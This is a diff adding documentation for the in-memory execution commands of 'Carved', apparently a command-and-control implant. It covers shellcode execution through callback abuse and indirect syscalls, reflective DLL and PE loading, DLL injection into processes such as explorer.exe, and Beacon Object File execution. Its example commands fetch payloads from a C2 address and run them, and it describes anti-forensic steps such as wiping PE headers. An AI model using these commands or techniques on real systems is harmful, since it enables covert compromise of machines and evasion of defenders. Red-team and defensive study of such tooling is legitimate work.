@@ -1,0 +1,262 @@
+---
+title: "Code execution commands: BOF, PE, DLL, shellcode"
+description: "Reference for carved's in-memory execution commands: execute shellcode, load_dll, load_pe, inject_dll, and bof with all supported methods and arguments."
+---
+
+Carved provides several in-memory execution primitives for running shellcode, loading DLLs and PEs into the current process, injecting DLLs into remote processes, and executing Beacon Object Files. All execution happens entirely in memory — no files are written to disk by the implant.
+
+## Command overview
+
+| Command | Arguments | Description |
+|---|---|---|
+| `execute` | `[{"method":"<method>"}]` | Run shellcode using a selected execution method |
+| `load_dll` | `<url>` | Reflectively load a DLL into the current process |
+| `load_pe` | `<url>` | Load and execute a PE in memory |
+| `inject_dll` | `<pid\|process> [url]` | Reflectively inject a DLL into a remote process |
+| `bof` | — | Execute a Beacon Object File |
+
+---
+
+## execute
+
+Runs raw shellcode using one of six execution methods. Shellcode bytes are transmitted in the task's `Data` field. The method is selected via a JSON argument; if no argument is provided, `indirect` is used by default.
+
+```bash
+execute
+```
+
+**Args format**
+
+```json
+{"method": "indirect"}
+```
+
+Valid methods: `enclave`, `indirect`, `once`, `enumpagefiles`, `linedda`, `vulkan`.
+
+<Warning>
+Shellcode must **not** call `ExitProcess` (or any function that terminates the process). If it does, the implant process will die. Use `ExitThread` instead, or ensure your shellcode returns normally.
+</Warning>
+
+On success: `shellcode executed using <method> method (<N> bytes)`.
+
+### Execution methods
+
+<Tabs>
+  <Tab title="indirect (default)">
+    The default method. Uses indirect syscalls throughout — no direct calls to suspicious Win32 APIs.
+
+    <Steps>
+      <Step title="Allocate memory">
+        Calls `NtAllocateVirtualMemory` with `PAGE_READWRITE` protection.
+      </Step>
+      <Step title="Copy shellcode">
+        Copies shellcode bytes into the allocated region.
+      </Step>
+      <Step title="Change protection">
+        Calls `NtProtectVirtualMemory` to set the region to `PAGE_EXECUTE_READ`.
+      </Step>
+      <Step title="Create thread">
+        Executes via `RtlCreateUserThread`. Returns asynchronously.
+      </Step>
+    </Steps>
+
+    ```json
+    {"method": "indirect"}
+    ```
+  </Tab>
+  <Tab title="enclave">
+    Loads shellcode into an RWX heap associated with .NET's CLR infrastructure and executes it through `LdrCallEnclave`.
+
+    <Steps>
+      <Step title="Load DLLs">
+        Loads `mscoree.dll` and `vdsutil.dll` into the process.
+      </Step>
+      <Step title="Get executable heap">
+        Retrieves an RWX heap via `GetProcessExecutableHeap`.
+      </Step>
+      <Step title="Allocate and copy">
+        Allocates space on that heap with `VdsHeapAlloc` and copies shellcode.
+      </Step>
+      <Step title="Execute">
+        Calls `LdrCallEnclave` to execute the shellcode.
+      </Step>
+    </Steps>
+
+    ```json
+    {"method": "enclave"}
+    ```
+  </Tab>
+  <Tab title="once">
+    Executes shellcode synchronously using the `RtlRunOnceExecuteOnce` callback mechanism. Blocks until the shellcode returns.
+
+    <Steps>
+      <Step title="Allocate and copy">
+        Allocates memory and copies shellcode.
+      </Step>
+      <Step title="Execute once">
+        Invokes shellcode via `RtlRunOnceExecuteOnce`. Execution is synchronous.
+      </Step>
+    </Steps>
+
+    ```json
+    {"method": "once"}
+    ```
+
+    <Warning>
+      This method is synchronous. The implant will block until the shellcode returns. Do **not** use shellcode that calls `ExitProcess`.
+    </Warning>
+  </Tab>
+  <Tab title="enumpagefiles">
+    Abuses the `EnumPageFilesW` callback mechanism in `kernelbase.dll` to execute shellcode. Synchronous.
+
+    ```json
+    {"method": "enumpagefiles"}
+    ```
+
+    <Warning>
+      Synchronous — the implant blocks until the callback returns.
+    </Warning>
+  </Tab>
+  <Tab title="linedda">
+    Abuses the `LineDDA` GDI callback in `gdi32.dll` to execute shellcode. Synchronous.
+
+    ```json
+    {"method": "linedda"}
+    ```
+
+    <Warning>
+      Synchronous — the implant blocks until the callback returns.
+    </Warning>
+  </Tab>
+  <Tab title="vulkan">
+    An additional shellcode execution method that uses the Vulkan graphics API as a callback vector.
+
+    ```json
+    {"method": "vulkan"}
+    ```
+  </Tab>
+</Tabs>
+
+---
+
+## load_dll
+
+Reflectively loads a DLL into the **current implant process**. The DLL can be supplied as a URL (fetched by the implant) or uploaded via the task `Data` field. The loader performs full section mapping, relocation processing, import resolution (including API-set schema), TLS callback execution, and invokes `DllMain`.
+
+```bash
+load_dll <url>
+```
+
+**Examples**
+
+```bash
+load_dll http://192.168.1.10:8443/payloads/tool.dll
+load_dll https://192.168.1.10:9000/payloads/tool.dll
+```
+
+You can also pass a JSON object:
+
+```json
+{"url": "http://192.168.1.10:8443/payloads/tool.dll"}
+```
+
+If the URL resolves to the same origin as the C2 server, the request is made over the encrypted C2 transport. External URLs are fetched with a raw HTTP request.
+
+On success: `DLL loaded locally`.
+
+---
+
+## load_pe
+
+Loads and executes a PE (`.exe`) entirely in memory. Supports the same URL or embedded data delivery as `load_dll`. After loading, the PE loader performs additional cleanup:
+
+- Wipes the PE headers from memory after mapping.
+- Clears the command line from the PEB.
+- Hooks exit functions (`ExitProcess`, `exit`, `_exit`, etc.) to `ExitThread` so the loaded PE cannot terminate the implant process.
+
+```bash
+load_pe <url>
+```
+
+**Examples**
+
+```bash
+load_pe http://192.168.1.10:8443/payloads/tool.exe
+```
+
+On success: `PE loaded (<N> bytes)`.
+
+<Note>
+The PE header wipe and command-line clearing help reduce the in-memory forensic footprint of the loaded executable.
+</Note>
+
+---
+
+## inject_dll
+
+Reflectively injects a DLL into a **remote process** identified by PID or process name. Uses `NtOpenProcess` (via indirect syscall) to open the target, then writes the DLL via `NtWriteVirtualMemory` and triggers `DllMain` via a shellcode stub.
+
+```bash
+inject_dll <pid|process> [url]
+```
+
+**Examples**
+
+<CodeGroup>
+
+```bash By PID
+inject_dll 5480 http://192.168.1.10:8443/payloads/tool.dll
+```
+
+```bash By process name
+inject_dll explorer.exe http://192.168.1.10:8443/payloads/tool.dll
+```
+
+</CodeGroup>
+
+Process name matching is case-insensitive. If multiple processes share the same name, the first match found in the snapshot is used.
+
+On success: `DLL injected into PID <pid>`.
+
+<Note>
+The target process handle is opened with `PROCESS_ALL_ACCESS` (`0x001F0FFF`) via `NtOpenProcess` (indirect syscall). Injection may require elevated privileges depending on the target process's integrity level.
+</Note>
+
+---
+
+## bof
+
+Executes a Beacon Object File (BOF) in memory. BOFs are x64 COFF object files, fully compatible with Cobalt Strike BOFs. The loader implements:
+
+- x64 COFF section parsing and mapping.
+- Relocation processing (`IMAGE_REL_AMD64_ADDR64`, `REL32`, `ADDR32NB`).
+- Dynamic import resolution via `DLL$Function` syntax.
+- GOT/BSS allocation for external symbols.
+- Memory protection adjustment per section characteristics.
+
+The Beacon API is implemented using `syscall.NewCallback` to create proper Windows-callable trampolines that bridge Go's calling convention and the Windows x64 ABI.
+
+```bash
+bof
+```
+
+BOF files are served from the `BOFs/` directory relative to the server's working directory. The web panel includes a BOF browser for selecting and executing BOFs. Args are packed into the standard BOF argument format automatically.
+
+**Args JSON format**
+
+```json
+{"url": "http://192.168.1.10:8443/BOFs/whoami.x64.o", "entry": "go"}
+```
+
+| Field | Default | Description |
+|---|---|---|
+| `url` | — | URL to the `.o` file (served from `BOFs/` on the server) |
+| `entry` | `"go"` | Entry point function name (standard for CS BOFs) |
+
+<Note>
+All Cobalt Strike compatible BOFs should work. The `BOFs/` directory ships with BOFs from TrustedSec's [CS-Situational-Awareness-BOF](https://github.com/trustedsec/CS-Situational-Awareness-BOF) and [CS-Remote-OPs-BOF](https://github.com/trustedsec/CS-Remote-OPs-BOF) repositories.
+</Note>
+
+<Warning>
+BOFs that crash typically have unhandled edge cases in argument parsing. Check the BOF's expected argument types if execution fails.
+</Warning>
